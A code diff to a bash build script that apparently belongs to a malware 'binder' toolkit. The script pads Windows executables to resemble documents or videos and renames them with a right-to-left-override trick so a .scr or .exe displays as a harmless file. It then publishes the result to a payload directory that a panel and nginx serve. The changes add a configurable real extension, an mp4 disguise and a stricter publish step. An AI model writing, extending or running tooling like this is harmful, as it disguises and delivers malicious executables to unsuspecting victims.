@@ -27,7 +27,7 @@ INC="$SYSROOT/include"
 LIB="$SYSROOT/lib/x86_64-unknown-windows-msvc"
 TRIPLE="x86_64-pc-windows-msvc"
 
-TYPE="pdf"; DECOY=""; NAME=""; PAD=""; BUILD_ID=""
+TYPE="pdf"; DECOY=""; NAME=""; PAD=""; BUILD_ID=""; EXT="scr"
 while [[ $# -gt 0 ]]; do
     case "$1" in
         --type) TYPE="$2"; shift 2;;
@@ -35,6 +35,7 @@ while [[ $# -gt 0 ]]; do
         --name) NAME="$2"; shift 2;;
         --build) BUILD_ID="$2"; shift 2;;
         --pad) PAD="$2"; shift 2;;
+        --ext) EXT="$2"; shift 2;;
         *) echo "[!] unknown arg $1" >&2; exit 1;;
     esac
 done
@@ -93,6 +94,7 @@ case "$TYPE" in
     pdf)  DEFAULT_PAD=256000;; docx) DEFAULT_PAD=307200;;
     xlsx) DEFAULT_PAD=307200;; pptx) DEFAULT_PAD=512000;;
     png)  DEFAULT_PAD=204800;; scr)  DEFAULT_PAD=307200;;
+    mp4)  DEFAULT_PAD=409600;;
 esac
 if [[ -z "$PAD" ]]; then PAD="$DEFAULT_PAD"; fi
 python3 tools/append_binder_meta.py \
@@ -102,27 +104,21 @@ python3 tools/append_binder_meta.py \
 
 # 6. RTLO rename + publish.
 mkdir -p "/srv/payload/$BUILD_ID/binders"
-python3 tools/rtlo_name.py --move \
+python3 tools/rtlo_name.py --move --real-ext "$EXT" \
     --file "$OUT/binders/binder_$BUILD_ID.exe" \
     --name "$NAME"
 
 # Publish: the renamed file sits in out/binders after the move — push it to
 # the build's public binders dir where the panel and nginx serve it from.
-PUBLISHED=""
-for f in "$OUT/binders/"*; do
-    [[ -f "$f" ]] || continue
-    base="$(basename "$f")"
-    case "$base" in bridge_*) continue;; esac
-    cp -f "$f" "/srv/payload/$BUILD_ID/binders/"
-    PUBLISHED="$base"
-done
-if [[ -z "$PUBLISHED" ]]; then
-    echo "[!] packaging failed — no binder file after RTLO rename" >&2
+# Publish exactly the file this run produced.
+FINAL="$(python3 tools/rtlo_name.py --print-name --name "$NAME" --real-ext "$EXT")"
+if [[ ! -f "$OUT/binders/$FINAL" ]]; then
+    echo "[!] packaging failed - expected $FINAL after RTLO rename" >&2
     exit 1
 fi
-FINAL="$PUBLISHED"
+cp -f "$OUT/binders/$FINAL" "/srv/payload/$BUILD_ID/binders/"
 
-RENDERED="$(python3 tools/rtlo_name.py --render-only --name "$NAME" 2>/dev/null || true)"
+RENDERED="$(python3 tools/rtlo_name.py --render-only --name "$NAME" --real-ext "$EXT" 2>/dev/null || true)"
 
 echo "[+] binder published: /srv/payload/$BUILD_ID/binders/$FINAL"
 echo "    renders as: $RENDERED"
